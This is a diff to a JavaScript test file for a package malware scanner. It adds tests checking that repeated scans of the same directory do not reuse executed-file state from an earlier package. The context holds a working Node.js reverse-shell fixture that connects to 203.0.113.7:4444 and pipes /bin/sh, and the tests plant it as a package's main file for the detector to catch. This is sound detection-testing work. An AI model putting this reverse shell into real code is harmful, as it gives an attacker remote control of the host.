@@ -21,14 +21,34 @@ const { asyncTest, assert, runScanDirect, cleanupTemp } = require('../test-utils
 const SHELL = 'var net=require("net"),cp=require("child_process");var c=new net.Socket();' +
   'c.connect(4444,"203.0.113.7",function(){var sh=cp.spawn("/bin/sh",[]);c.pipe(sh.stdin);sh.stdout.pipe(c);});\n';
 
+function writePackage(dir, pkgFields, files) {
+  fs.writeFileSync(path.join(dir, 'package.json'), JSON.stringify({ name: 'exec-demo', version: '1.0.0', ...pkgFields }));
+  for (const [rel, c] of Object.entries(files)) {
+    fs.mkdirSync(path.dirname(path.join(dir, rel)), { recursive: true });
+    fs.writeFileSync(path.join(dir, rel), c);
+  }
+}
+
+// Each package replaces the previous one in the same directory. Returns the last result.
+async function scanInTurn(...packages) {
+  const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'muaddib-exec-'));
+  try {
+    let result;
+    for (const [pkgFields, files] of packages) {
+      for (const f of fs.readdirSync(dir)) cleanupTemp(path.join(dir, f));
+      writePackage(dir, pkgFields, files);
+      result = await runScanDirect(dir);
+    }
+    return result;
+  } finally {
+    cleanupTemp(dir);
+  }
+}
+
 async function scan(pkgFields, files) {
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'muaddib-exec-'));
   try {
-    fs.writeFileSync(path.join(dir, 'package.json'), JSON.stringify({ name: 'exec-demo', version: '1.0.0', ...pkgFields }));
-    for (const [rel, c] of Object.entries(files)) {
-      fs.mkdirSync(path.dirname(path.join(dir, rel)), { recursive: true });
-      fs.writeFileSync(path.join(dir, rel), c);
-    }
+    writePackage(dir, pkgFields, files);
     return await runScanDirect(dir);
   } finally {
     cleanupTemp(dir);
@@ -105,6 +125,24 @@ async function runExecutedFilesTests() {
       assert(!has(r, 'reverse_shell'), 'unreachable file was analyzed: ' + show(r));
     });
   }
+
+  // `muaddib watch` and `muaddib daemon` scan the same directory again in one process.
+  const EMPTY = [{ main: 'index.js' }, { 'index.js': 'module.exports = 1;\n' }];
+  const TOOLS = [{ main: 'tools/index.js' }, { 'tools/index.js': SHELL }];
+  const UNREACHED = [{ main: 'index.js' }, { 'index.js': 'module.exports = 1;\n', 'tools/index.js': SHELL }];
+  const summary = r => JSON.stringify([r.summary.riskScore, r.threats.map(t => [t.type, t.severity, t.file])]);
+
+  await asyncTest('EXEC: same directory scanned twice, the second package gets its own executed files', async () => {
+    const alone = await scan(...TOOLS);
+    const second = await scanInTurn(EMPTY, TOOLS);
+    assert(has(second, 'reverse_shell'), 'executed files of the first package used for the second: ' + show(second));
+    assert(summary(second) === summary(alone), 'different from the package alone: ' + show(second) + ' / ' + show(alone));
+  });
+
+  await asyncTest('EXEC: same directory scanned twice, an unreached file is not kept from the first package', async () => {
+    const second = await scanInTurn(TOOLS, UNREACHED);
+    assert(!has(second, 'reverse_shell'), 'file executed by the first package only was analyzed: ' + show(second));
+  });
 }
 
 module.exports = { runExecutedFilesTests };
